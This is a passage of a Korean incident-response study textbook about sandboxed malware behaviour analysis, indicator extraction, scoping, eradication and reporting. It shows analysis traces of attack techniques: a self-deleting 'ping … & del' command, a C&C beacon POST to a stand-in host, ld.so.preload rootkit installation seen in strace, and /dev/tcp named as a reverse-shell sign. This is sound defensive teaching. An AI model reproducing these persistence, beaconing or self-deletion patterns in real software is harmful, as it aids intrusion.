+<figcaption><b>그림 K18-17</b> 행위 분석 환경. 표본이 실제 인터넷·사내망에 닿지 않게 하면서, 가짜 서비스로 악성코드가 "통신에 성공했다"고 믿고 다음 행동을 하게 만든다. 이렇게 격리해 실행하는 환경을 샌드박스(Sandbox)라 한다.</figcaption>
+</figure>
+
+<ol class="steps">
+<li>표본의 해시(SHA-256)를 기록하고, 외부 평판 서비스에는 파일이 아니라 해시만 조회한다.</li>
+<li>분석 VM의 깨끗한 상태를 스냅샷으로 저장하고, 감시 도구를 켠 뒤 레지스트리·파일 1차 스냅샷을 뜬다.</li>
+<li>표본을 실행하고 충분한 시간(수 분 이상) 관찰한다. 사용자 조작을 흉내 내기도 한다.</li>
+<li>2차 스냅샷을 떠 1차와 비교하고, 이벤트 기록과 패킷을 반출한다.</li>
+<li>VM을 실행 전 스냅샷으로 되돌린다.</li>
+</ol>
+
+<h3>관찰 ① 전후 비교</h3>
+
+<pre><code>----------------------------------
+Values added: 1
+----------------------------------
+HKU\S-1-5-21-…-1001\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate: "C:\Users\analyst\AppData\Roaming\Microsoft\Windows\svchost.exe"
+----------------------------------
+Files added: 2
+----------------------------------
+C:\Users\analyst\AppData\Roaming\Microsoft\Windows\svchost.exe
+C:\Users\analyst\AppData\Local\Temp\~DF3A1.tmp
+----------------------------------
+Files deleted: 1
+----------------------------------
+C:\Users\analyst\Desktop\update.exe
+----------------------------------
+Total changes: 4</code></pre>
+
+<p>Regshot 같은 전후 비교 도구의 결과다(형식 일부 단순화).</p>
+
+<ul>
+<li><strong>Values added</strong>: 사용자 Run 키에 값이 하나 생겼다. 5절 PC-23에서 본 것과 같은 이름·경로다. 실제 감염과 분석 결과가 같은 표본임을 확인해 준다.</li>
+<li><strong>Files added</strong>: 시스템 프로세스 이름으로 위장한 복사본, 그리고 임시 파일 하나(설정이나 수집 자료를 담는 경우가 많다. 내용은 반출해 따로 본다).</li>
+<li><strong>Files deleted</strong>: 실행한 원본이 사라졌다. 자기 자신을 지워 처음 실행된 위치의 흔적을 없앤다. 실제 PC-23에서는 백신이 지워지기 전에 탐지했다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" xmlns="http://www.w3.org/2000/svg"><title>실행 전후 시스템 상태 비교</title><defs><marker id="k18m20" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="150" y="20" class="t-c t-b">실행 전(1차 스냅샷)</text><text x="570" y="20" class="t-c t-b">실행 후(2차 스냅샷)</text>
+<rect x="20" y="34" width="260" height="40" rx="6" class="bx-plain"/><text x="150" y="59" class="t-c t-sk">Desktop\update.exe</text>
+<rect x="20" y="84" width="260" height="40" rx="6" class="bx"/><text x="150" y="109" class="t-c t-sk">Run 키: OneDrive 등 기존 값</text>
+<rect x="20" y="134" width="260" height="40" rx="6" class="bx"/><text x="150" y="159" class="t-c t-sk">Roaming\Microsoft\Windows\ (없음)</text>
+<rect x="440" y="34" width="260" height="40" rx="6" class="bx"/><text x="570" y="59" class="t-c t-sb">(삭제됨) 자기 삭제</text>
+<rect x="440" y="84" width="260" height="40" rx="6" class="bx-cipher"/><text x="570" y="103" class="t-c t-sk">+ WindowsUpdate =</text><text x="570" y="118" class="t-c t-sk">…\svchost.exe</text>
+<rect x="440" y="134" width="260" height="40" rx="6" class="bx-cipher"/><text x="570" y="159" class="t-c t-sk">+ svchost.exe (위장 복사본)</text>
+<rect x="440" y="184" width="260" height="34" rx="6" class="bx-cipher"/><text x="570" y="206" class="t-c t-sk">+ Temp\~DF3A1.tmp</text>
+<path d="M280 54 L438 54" class="ln" marker-end="url(#k18m20)"/><path d="M280 104 L438 104" class="ln" marker-end="url(#k18m20)"/><path d="M280 154 L438 154" class="ln" marker-end="url(#k18m20)"/>
+<text x="360" y="200" class="t-c t-s">차이만 보면</text><text x="360" y="216" class="t-c t-s">"무엇이 바뀌었나"</text>
+</svg>
+<figcaption><b>그림 K18-18</b> 전후 스냅샷의 차이. 비교 결과는 "무엇이 남았나"만 보여 준다. 실행 중에 생겼다 사라진 것(임시 프로세스, 메모리에서만 한 일)은 실시간 감시 기록(Sysmon, Process Monitor)으로 보완한다.</figcaption>
+</figure>
+
+<h3>관찰 ② 실시간 이벤트와 패킷</h3>
+
+<pre><code>UtcTime (Sysmon)         ID  Image                     내용
+2026-12-08 05:40:10.112   1  …\Roaming\…\svchost.exe   프로세스 생성, 부모 update.exe
+2026-12-08 05:40:10.240   1  C:\Windows\System32\cmd.exe  명령줄: cmd.exe /c ping 127.0.0.1 -n 3 &gt; nul &amp; del "C:\Users\analyst\Desktop\update.exe"
+2026-12-08 05:40:11.905  22  …\Roaming\…\svchost.exe   DNS 질의 cdn-upd.example.net → 198.51.100.23(가짜 DNS 응답)
+2026-12-08 05:40:11.990   3  …\Roaming\…\svchost.exe   TCP 10.0.2.15:49721 → 198.51.100.23:80
+
+POST /gate.php HTTP/1.1
+Host: cdn-upd.example.net
+User-Agent: Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 40
+
+id=PC-ANALYST-7F3A&amp;os=10.0&amp;v=2.1&amp;st=idle</code></pre>
+
+<ul>
+<li><strong>2행</strong>: <code>ping 127.0.0.1 -n 3</code>으로 몇 초 기다린 뒤(<code>-n 3</code>은 세 번 보내기) 원본을 지운다. 실행 중인 파일은 지울 수 없으므로 원본 프로세스가 끝날 시간을 버는 것이다. 관찰 ①의 "Files deleted"가 이 명령에서 나왔다.</li>
+<li><strong>3~4행</strong>: C&amp;C 도메인을 묻고, 그 IP의 80번으로 연결한다. 분석 환경은 가짜 DNS가 응답했지만 도메인 이름 자체가 지표다.</li>
+<li><strong>HTTP 요청</strong>: 감염 PC 식별자, OS 버전, 악성코드 버전, 상태를 보고한다. 사용자 에이전트가 윈도우 7의 IE 8인데 분석 VM은 윈도우 10이다. 프로그램에 고정된 문자열이므로 이 값 자체를 네트워크 탐지 규칙에 쓸 수 있다. 본문 길이 40바이트가 Content-Length와 맞는다.</li>
+</ul>
+
+<h3>관찰 ③ 비콘 주기 계산</h3>
+
+<p>비콘(Beacon)은 감염된 시스템이 C&amp;C 서버에 일정한 간격으로 보내는 생존 신호·지시 요청이다. 사람의 웹 사용은 불규칙하고 비콘은 규칙적이므로, 간격을 계산하면 프로그램의 통신인지 판단할 수 있다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 210" role="img" xmlns="http://www.w3.org/2000/svg"><title>비콘 간격 계산 예</title><defs></defs>
+<path d="M40 90 L690 90" class="ln-thin"/>
+<circle cx="60" cy="90" r="7" class="bx-cipher"/><circle cx="200" cy="90" r="7" class="bx-cipher"/><circle cx="335" cy="90" r="7" class="bx-cipher"/><circle cx="480" cy="90" r="7" class="bx-cipher"/><circle cx="615" cy="90" r="7" class="bx-cipher"/>
+<text x="60" y="66" class="t-c t-m">10:13:04</text><text x="200" y="66" class="t-c t-m">10:14:05</text><text x="335" y="66" class="t-c t-m">10:15:03</text><text x="480" y="66" class="t-c t-m">10:16:06</text><text x="615" y="66" class="t-c t-m">10:17:04</text>
+<text x="130" y="120" class="t-c t-b">61초</text><text x="267" y="120" class="t-c t-b">58초</text><text x="407" y="120" class="t-c t-b">63초</text><text x="547" y="120" class="t-c t-b">58초</text>
+<path d="M68 104 L192 104" class="ln-dash"/><path d="M208 104 L327 104" class="ln-dash"/><path d="M343 104 L472 104" class="ln-dash"/><path d="M488 104 L607 104" class="ln-dash"/>
+<rect x="60" y="142" width="600" height="56" rx="6" class="bx-key"/>
+<text x="360" y="164" class="t-c t-sk">평균 = (61 + 58 + 63 + 58) ÷ 4 = 240 ÷ 4 = 60초</text>
+<text x="360" y="186" class="t-c t-sk">편차 −2 ~ +3초(약 ±5%) → 60초 주기에 지터(jitter)를 섞은 자동 통신</text>
+<text x="10" y="22" class="t-s">프록시 로그의 PC-23 → cdn-upd.example.net POST 시각</text>
+</svg>
+<figcaption><b>그림 K18-19</b> 비콘 간격 계산. 일부러 간격을 조금씩 흔드는 것(지터)은 "정확히 60초"를 찾는 단순한 탐지를 피하려는 것이다. 평균 주위에 좁게 몰려 있으면 여전히 자동 통신으로 판단한다(간격은 그림 K18-12의 6·7행을 이어서 기록한 값).</figcaption>
+</figure>
+
+<h3>리눅스 표본: 시스템 호출 추적</h3>
+
+<p>4절 web02에서 확보한 드로퍼(Dropper, 다른 악성 파일을 떨어뜨려 설치하는 프로그램)를 리눅스 분석 VM에서 root로 실행하며 <code>strace</code>로 시스템 호출을 기록했다. root로 실행한 것은 실제 침입자가 root 권한으로 실행했을 때의 행위를 모두 보려는 것이다.</p>
+
+<pre><code>$ sudo strace -f -e trace=process,file,network -o trace.txt ./sample
+$ grep -E 'execve|openat|clone|connect|unlink' trace.txt     (일부 줄 생략, 주소값 줄임)
+3101  execve("./sample", ["./sample"], 0x7ffc… /* 22 vars */) = 0
+3101  openat(AT_FDCWD, "/usr/lib/x86_64-linux-gnu/.cache/kdevtmpd", O_WRONLY|O_CREAT|O_TRUNC, 0755) = 3
+3101  openat(AT_FDCWD, "/usr/lib/x86_64-linux-gnu/libnetsvc.so.1", O_WRONLY|O_CREAT|O_TRUNC, 0755) = 3
+3101  openat(AT_FDCWD, "/etc/ld.so.preload", O_WRONLY|O_CREAT|O_APPEND, 0644) = 3
+3101  clone(child_stack=NULL, flags=CLONE_CHILD_CLEARTID|CLONE_CHILD_SETTID|SIGCHLD, child_tidptr=0x7f…) = 3102
+3102  execve("/usr/lib/x86_64-linux-gnu/.cache/kdevtmpd", ["[kdevtmpd]"], 0x7ffc… /* 22 vars */) = 0
+3102  connect(3, {sa_family=AF_INET, sin_port=htons(443), sin_addr=inet_addr("198.51.100.50")}, 16) = -1 EINPROGRESS (Operation now in progress)
+3101  unlink("./sample") = 0</code></pre>
+
+<ul>
+<li><strong>명령</strong>: <code>-f</code>는 자식 프로세스까지 따라간다(그래서 줄 앞에 PID가 붙는다). <code>-e trace=process,file,network</code>는 프로세스 생성·종료, 파일 이름을 받는 호출, 네트워크 호출만 고른다. <code>-o</code>는 결과 파일.</li>
+<li><strong>2~3행</strong>: 숨김 디렉터리에 실행 파일을, 시스템 라이브러리 디렉터리에 그럴듯한 이름의 공유 라이브러리를 쓴다(<code>O_CREAT|O_TRUNC</code> 새로 만들기, 0755 실행 권한).</li>
+<li><strong>4행</strong>: <code>/etc/ld.so.preload</code>에 덧붙인다(<code>O_APPEND</code>). 4절에서 본 라이브러리 선적재형 루트킷의 설치 장면이다.</li>
+<li><strong>5~6행</strong>: 자식을 만들어 숨긴 실행 파일을 실행하면서 프로세스 이름(argv[0])을 <code>[kdevtmpd]</code>로 준다. 4절에서 busybox ps로 본 커널 스레드 위장 이름이다.</li>
+<li><strong>7행</strong>: 198.51.100.50의 443번으로 연결을 시작한다. 비차단 소켓이라 EINPROGRESS(연결 진행 중)가 돌아온다. 실패가 아니다. 4절 경계 방화벽 로그의 목적지와 같다.</li>
+<li><strong>8행</strong>: 드로퍼가 자신을 지운다.</li>
+</ul>
+
+<h3>지표로 정리하기</h3>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>종류</th><th>이 장의 사례에서 나온 값</th><th>어디에 쓰나</th></tr></thead>
+<tbody>
+<tr><td>파일 해시</td><td>update.exe, svchost.exe(위장), sample, kdevtmpd, libnetsvc.so.1의 SHA-256</td><td>EDR·백신 차단, 전 PC 파일 검색</td></tr>
+<tr><td>파일 경로·이름</td><td><code>…\Roaming\Microsoft\Windows\svchost.exe</code>, <code>/usr/lib/x86_64-linux-gnu/.cache/</code>, <code>/etc/ld.so.preload</code>의 내용</td><td>이름이 바뀌어도 위치 규칙으로 탐지</td></tr>
+<tr><td>레지스트리</td><td><code>…\CurrentVersion\Run\WindowsUpdate</code></td><td>지속성 점검, 근절 확인</td></tr>
+<tr><td>도메인·IP</td><td>cnt.example.net, 198.51.100.77, cdn-upd.example.net(198.51.100.23), 198.51.100.88, 198.51.100.50, 203.0.113.7, 198.51.100.9</td><td>프록시·DNS·방화벽 차단, 과거 로그 검색</td></tr>
+<tr><td>네트워크 아티팩트(Artifact)</td><td>POST <code>/gate.php</code>, 고정 User-Agent "MSIE 8.0; Windows NT 6.1", 약 60초 주기</td><td>IDS 규칙, 프록시 이상 탐지(Anomaly Detection)</td></tr>
+<tr><td>행위</td><td>브라우저 → 임시 폴더 실행 파일, 웹 서버 계정 → 셸 → 외부 연결, ld.so.preload 쓰기</td><td>EDR 행위 규칙. 도구가 바뀌어도 남는다</td></tr>
+</tbody>
+</table>
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 260" role="img" xmlns="http://www.w3.org/2000/svg"><title>지표 종류별로 공격자가 바꾸기 어려운 정도</title><defs><marker id="k18m21" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M260 20 L440 20 L500 240 L200 240 Z" class="bx-note"/>
+<path d="M243 80 L457 80" class="ln-thin"/><path d="M233 120 L467 120" class="ln-thin"/><path d="M222 160 L478 160" class="ln-thin"/><path d="M211 200 L489 200" class="ln-thin"/><path d="M254 42 L446 42" class="ln-thin"/>
+<text x="350" y="36" class="t-c t-sk t-b">TTP(전술·기법·절차)</text>
+<text x="350" y="66" class="t-c t-sk">공격 도구</text>
+<text x="350" y="104" class="t-c t-sk">네트워크·호스트 아티팩트</text>
+<text x="350" y="144" class="t-c t-sk">도메인 이름</text>
+<text x="350" y="184" class="t-c t-sk">IP 주소</text>
+<text x="350" y="226" class="t-c t-sk">해시값</text>
+<path d="M560 230 L560 30" class="ln" marker-end="url(#k18m21)"/>
+<text x="575" y="40" class="t-sk">바꾸기 어렵다</text><text x="575" y="58" class="t-s">차단하면 공격자가 아프다</text>
+<text x="575" y="226" class="t-sk">바꾸기 쉽다</text><text x="575" y="208" class="t-s">한 바이트만 바꿔도 달라짐</text>
+<text x="20" y="226" class="t-s">update.exe의 SHA-256</text>
+<text x="20" y="184" class="t-s">198.51.100.23</text>
+<text x="20" y="144" class="t-s">cdn-upd.example.net</text>
+<text x="20" y="104" class="t-s">/gate.php, 고정 UA</text>
+<text x="20" y="66" class="t-s">익스플로잇 킷 종류</text>
+<text x="20" y="36" class="t-s">웹 계정→셸→외부 연결</text>
+</svg>
+<figcaption><b>그림 K18-20</b> 지표 종류별로 공격자가 바꾸기 어려운 정도. 흔히 "고통의 피라미드(Pyramid of Pain)"로 부른다. 해시는 정확하지만 다시 컴파일하면 끝이고, 행위, 곧 TTP(Tactics, Techniques, and Procedures: 전술·기법·절차)를 막는 탐지는 도구가 바뀌어도 살아남는다. 왼쪽은 이 장의 예.</figcaption>
+</figure>
+
+<div class="deep"><strong>심화 — 샌드박스가 "아무 일도 없었다"고 할 때</strong>
+<p>악성코드 일부는 분석 환경을 알아보고 행동을 멈춘다. 실행 직후 오래 잠들기(분석 시간이 끝나기를 기다림), 가상 머신의 흔적(가상화 도구 프로세스, 가상 NIC[Network Interface Card]의 MAC 주소[Media Access Control Address] 앞부분, 적은 CPU 수·메모리) 확인, 마우스 움직임·최근 문서 같은 실사용 흔적 확인, 특정 국가 언어 설정 확인, 인터넷 연결 확인이 흔하다. 6절의 선별 전달도 같은 생각이다. 그래서 "샌드박스에서 행위 없음"은 "정상"이 아니라 "이 환경에서는 행동하지 않았음"이다. 실행 시간을 늘리고, 실제 사용 흔적이 있는 환경을 만들고, 정적 분석(문자열·임포트 함수)으로 숨은 기능을 확인해 보완한다.</p>
+</div>
+
+<div class="tip"><strong>답안 쓰는 법 — 행위 분석</strong>
+<ul>
+<li>"이 악성코드의 행위를 서술하라": 설치(어디에 무슨 이름으로) → 지속성(어떤 자동 실행 위치) → 은폐(자기 삭제, 이름 위장) → 통신(어디로, 어떤 주기·형식) → 기능(보고 내용, 추가 내려받기) 순.</li>
+<li>"차단·탐지할 지표를 쓰라": 종류를 섞어 쓴다. 해시만 쓰면 부분 점수다. 도메인·IP, 경로·레지스트리, 네트워크 아티팩트(URL 경로, UA), 행위를 함께.</li>
+<li>정적·동적 분석의 차이는 "실행하느냐"다. 정적: 안전하지만 패킹·난독화(Obfuscation)에 막힘. 동적: 실제 행위를 보지만 회피·감염 위험.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>표본을 사내 PC나 인터넷에 연결된 환경에서 실행한다. 분석이 곧 새 감염이 된다.</li>
+<li>표본 파일을 공개 분석 서비스에 올린다. 표적형이면 공격자가 탐지 사실을 알게 되고, 문서형 표본이면 내부 자료가 공개된다. 먼저 해시만 조회한다.</li>
+<li>strace의 <code>EINPROGRESS</code>를 "연결 실패"로 읽는다. 비차단 연결의 정상 반환이다.</li>
+<li>이름이 svchost.exe이니 정상이라고 쓴다. 경로(System32 밖), 부모 프로세스(services.exe가 아님), 서명으로 판단한다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 8 -->
+<h2 id="s8">8. 범위 확인·근절·복구와 보고</h2>
+
+<p>범위 확인(Scoping)은 한 시스템의 분석에서 얻은 침해 지표로 조직 전체의 기록을 검색해, 같은 공격에 영향을 받은 시스템·계정·데이터를 모두 찾아내는 일이다. 3~7절의 사고는 모두 경보가 난 한 대에서 시작했지만, 5절의 10.10.9.12처럼 경보 없이 감염된 시스템이 있었다. 대응 절차 전체(국내 7단계, NIST 4단계)와 격리·근절·복구의 정의는 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html#s10">필기 SECTION 28의 10절</a>에 있다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" xmlns="http://www.w3.org/2000/svg"><title>침해 지표 검색의 반복 고리</title><defs><marker id="k18m22" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="30" width="150" height="56" rx="8" class="bx-cipher"/><text x="95" y="54" class="t-c t-b">경보 난 시스템</text><text x="95" y="74" class="t-c t-s">분석</text>
+<rect x="210" y="30" width="150" height="56" rx="8" class="bx-key"/><text x="285" y="54" class="t-c t-b">지표 추출</text><text x="285" y="74" class="t-c t-s">IP·도메인·해시·행위</text>
+<rect x="400" y="30" width="150" height="56" rx="8" class="bx-proc"/><text x="475" y="54" class="t-c t-b">전사 검색</text><text x="475" y="74" class="t-c t-s">프록시·DNS·EDR·SIEM</text>
+<rect x="580" y="30" width="130" height="56" rx="8" class="bx-cipher"/><text x="645" y="54" class="t-c t-b">새 감염 발견</text><text x="645" y="74" class="t-c t-s">다른 PC·서버</text>
+<path d="M170 58 L208 58" class="ln" marker-end="url(#k18m22)"/><path d="M360 58 L398 58" class="ln" marker-end="url(#k18m22)"/><path d="M550 58 L578 58" class="ln" marker-end="url(#k18m22)"/>
+<path d="M645 86 L645 130 L95 130 L95 88" class="ln-dash" marker-end="url(#k18m22)"/>
+<text x="110" y="152" class="t-s">새로 찾은 시스템 분석 → 새 지표 → 다시 검색</text>
+<rect x="300" y="170" width="300" height="40" rx="8" class="bx-proc"/><text x="450" y="195" class="t-c t-b">새 지표·새 감염이 더 없을 때 범위 확정</text>
+<path d="M475 86 L460 168" class="ln" marker-end="url(#k18m22)"/>
+<text x="360" y="232" class="t-c t-s">범위가 확정되기 전에 근절을 시작하면 남은 거점에서 공격자가 돌아온다</text>
+</svg>
+<figcaption><b>그림 K18-21</b> 지표 검색의 반복 고리. 근절과 복구는 범위가 확정된 뒤 한꺼번에 하는 것이 원칙이다. 하나씩 치료하면 공격자가 눈치채고 다른 거점으로 옮겨 간다.</figcaption>
+</figure>
+
+<pre><code>$ cat ioc-net.txt
+198.51.100.77
+198.51.100.88
+198.51.100.50
+cdn-upd.example.net
+cnt.example.net
+$ zcat -f /var/log/squid/access.log* | grep -F -f ioc-net.txt | awk '{print $3}' | sort | uniq -c | sort -rn
+     62 10.10.5.23
+     45 10.10.9.12
+     31 10.20.3.14
+     27 10.20.3.22
+     12 10.20.5.7
+      2 10.10.7.41</code></pre>
+
+<ul>
+<li><code>zcat -f</code>: 압축된 옛 로그(.gz)는 풀고, 압축되지 않은 파일은 그대로 출력한다. 순환된 로그까지 한 번에 검색하려는 것이다.</li>
+<li><code>grep -F -f ioc-net.txt</code>: 파일의 각 줄을 정규식이 아닌 고정 문자열(-F)로, 여러 패턴을 한꺼번에(-f) 찾는다. IP의 점(.)이 정규식에서 "아무 문자"로 해석되는 문제를 피한다.</li>
+<li><code>sort -rn</code>: 횟수(숫자)의 내림차순. 10.20.5.7은 경보 목록에 없던 PC다. 워터링 홀(6절)의 네 번째 피해자로, 바로 분석 대상에 넣는다.</li>
+</ul>
+
+<h3>근절: 정리할까, 다시 설치할까</h3>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>공격자가 얻은 권한</th><th>루트킷·커널 변조</th><th>판단</th><th>이 장의 예</th></tr></thead>
+<tbody>
+<tr><td>서비스 계정(www-data 등)</td><td>없음</td><td>원인 수정 + 지속성·파일 정리 후 강화 감시. 권한 상승 흔적이 조금이라도 있으면 재구축</td><td>3절 web01</td></tr>
+<tr><td>일반 사용자</td><td>없음</td><td>정리 가능하나 추가 내려받기를 다 확인할 수 없으면 재설치가 안전</td><td>5절 PC-23</td></tr>
+<tr><td>관리자·root</td><td>의심 또는 확인</td><td><strong>재설치</strong>. 침입 이전 백업만 쓰고, 모든 비밀값 교체</td><td>4절 web02·db02</td></tr>
+</tbody>
+</table>
+</div>
+
+<h3>보고서에 들어갈 것</h3>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>항목</th><th>내용</th><th>3절 사고로 쓰면</th></tr></thead>
+<tbody>
+<tr><td>개요</td><td>무엇이, 언제, 어디서, 얼마나</td><td>12-08 03:41 web01 명령 삽입 → 리버스 셸, 04:05 탐지</td></tr>
+<tr><td>타임라인</td><td>시간대 명시, 근거 로그 표시</td><td>그림 K18-4</td></tr>
+<tr><td>원인</td><td>침투 경로와 근본 원인</td><td>ping.php 입력 검증 부재, 아웃바운드 무제한</td></tr>
+<tr><td>영향</td><td>권한 수준, 접근 가능했던 데이터, 유출 여부(확인된 것과 추정 구분)</td><td>www-data 권한, DB 설정 파일 열람 가능, 유출은 미확인</td></tr>
+<tr><td>조치</td><td>격리·근절·복구 내역과 시각</td><td>3절 대응 표</td></tr>
+<tr><td>권고</td><td>재발 방지, 탐지 보강, 절차 개선</td><td>입력 검증 표준, Egress 필터링, auditd 규칙 전 서버 적용</td></tr>
+<tr><td>부록</td><td>침해 지표 목록, 증거 해시, 연계 보관 기록</td><td>7절 지표 표</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>개인정보 유출이나 법령상 신고 대상 침해사고에 해당하면 정해진 기한 안에 신고·통지해야 한다. 신고 대상과 기한은 법령 장(<a href="k21-laws.html">K21</a>)에서 다룬다.</p>
+
+<div class="tip"><strong>답안 쓰는 법 — 대응 서술형</strong>
+<ul>
+<li>순서를 지킨다: 증거 보존 → 격리 → (범위 확인) → 근절 → 복구 → 사고 후 활동. "복구 후 원인 분석"은 순서가 틀린 답이다.</li>
+<li>각 단계에 이 사고의 고유명사를 넣는다. "악성 IP 차단"보다 "203.0.113.7과 198.51.100.9를 경계 방화벽에서 차단"이 점수가 된다.</li>
+<li>보고서는 확인된 사실과 추정을 구분한다고 한 줄 쓴다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>경보가 난 시스템만 치료하고 종결한다. 지표 검색으로 범위를 확인하지 않으면 같은 공격자의 다른 거점이 남는다.</li>
+<li>사고 대응 연락을 감염된 메일 시스템으로 주고받는다. 공격자가 볼 수 있다. 대역 외(Out-of-Band) 연락 수단을 쓴다.</li>
+<li>침입 시점을 확인하지 않고 가장 최근 백업으로 복원한다. 백업에 백도어가 들어 있을 수 있다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 9 -->
+<h2 id="s9">9. 한눈에 정리</h2>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>시나리오</th><th>한 문장 정의</th><th>결정적 근거</th><th>대응 핵심어</th></tr></thead>
+<tbody>
+<tr><td>리버스 셸</td><td>침해된 시스템이 공격자에게 먼저 연결을 열어 셸을 넘겨주는 원격 제어</td><td>웹 서버 → 셸 프로세스, 셸 fd 0·1·2 = 외부 소켓, 웹 계정의 아웃바운드 SYN, <code>/dev/tcp</code></td><td>입력 검증, Egress 필터링(허용 목록), execve 감사</td></tr>
+<tr><td>루트킷</td><td>얻은 관리자 권한을 숨겨서 유지하는 도구 모음</td><td>관점 사이의 불일치(외부·정적 도구 vs 시스템 도구), ld.so.preload, 커널 오염 값·dmesg</td><td>메모리 먼저 확보, 재설치, 비밀값 전부 교체</td></tr>
+<tr><td>드라이브 바이 다운로드</td><td>방문만으로 취약점을 통해 악성코드가 설치되는 공격</td><td>정상 사이트 → 리다이렉트 → 랜딩 → 실행 파일 수 초 연쇄, 브라우저가 부모인 실행 파일</td><td>유포지·C&amp;C 차단, 경유지 통보, 패치 관리</td></tr>
+<tr><td>워터링 홀</td><td>표적 집단이 찾는 사이트를 변조해 기다리는 표적형 공격</td><td>같은 조직 다수가 같은 사이트 경유 감염, 정상 파일에 외부 스크립트 추가, 표적 IP에만 공격 코드</td><td>양쪽 대응(경유지 계정·무결성, 표적 범위 확인), 지표 공유</td></tr>
+<tr><td>악성코드 행위 분석</td><td>격리 환경에서 실행하며 변화를 관찰하는 동적 분석</td><td>전후 비교, Sysmon 1·3·11·13·22, strace, 비콘 간격</td><td>지표 종류를 섞어 추출, 전사 검색, 행위 기반 탐지(Behavior-Based Detection)</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="key"><strong>핵심 정리</strong>
+<ul>
+<li>침해사고 시나리오의 분석 = 세 갈래 증거(네트워크·호스트·애플리케이션)를 <strong>시각을 맞춰</strong> 한 줄로 세우고 공격 단계를 읽는 일. UTC(Z, UtcTime)와 KST(+0900)를 먼저 맞춘다.</li>
+<li>인과는 공통값 두 개 이상(같은 초 + 같은 PID/IP/UID)으로 주장한다.</li>
+<li>auditd: <code>syscall=59</code>(x86-64 execve), <code>auid=4294967295</code>(로그인 없는 데몬 프로세스), 공백 든 인자는 16진수 → <code>ausearch -i</code>.</li>
+<li>리버스 셸의 서버 쪽 포트는 임시 포트, 고정 포트는 공격자 쪽. 대책의 핵심은 아웃바운드 허용 목록.</li>
+<li>루트킷 판단은 "어느 두 관점 사이에서 어긋나는가". 정적 도구에 보이면 라이브러리 층, 외부에서만 보이면 커널 층.</li>
+<li>tainted 값은 비트 합. 4096(O 트리 밖 모듈) + 8192(E 서명 없는 모듈) = 12288. 재부팅 전까지 남는다.</li>
+<li>Squid 기본 로그: 1열 유닉스 시각, 2열 처리 밀리초, 3열 클라이언트, 4열 캐시 결과/상태, 10열 Content-Type.</li>
+<li>드라이브 바이 다운로드 = 감염 방식, 워터링 홀 = 표적 선택 방식. 경유지는 피해자, 차단 대상은 유포지·C&amp;C.</li>
+<li>선별 전달 때문에 외부 재현 실패는 "정상"의 근거가 아니다. 샌드박스의 "행위 없음"도 마찬가지다.</li>
+<li>지표는 해시 → IP → 도메인 → 아티팩트 → 도구 → TTP로 갈수록 공격자가 바꾸기 어렵다. 범위 확인 후 한꺼번에 근절, root를 빼앗겼으면 재설치.</li>
+</ul>
+</div>
+
+</body>
+</html>
